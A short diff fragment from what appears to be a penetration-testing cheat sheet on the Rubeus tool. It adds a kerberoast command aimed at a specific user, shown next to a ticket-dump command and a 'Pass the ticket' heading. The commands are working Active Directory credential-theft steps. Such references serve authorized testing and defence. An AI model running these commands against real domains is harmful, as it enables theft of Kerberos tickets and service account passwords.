@@ -30,6 +30,7 @@ Rubeus.exe dump /luid:<luid> /service:<service>
 
 ```
 Rubeus.exe kerberoast
+Rubeus.exe kerberoast /user:<username> /nowrap
 ```
 
 ## Pass the ticket
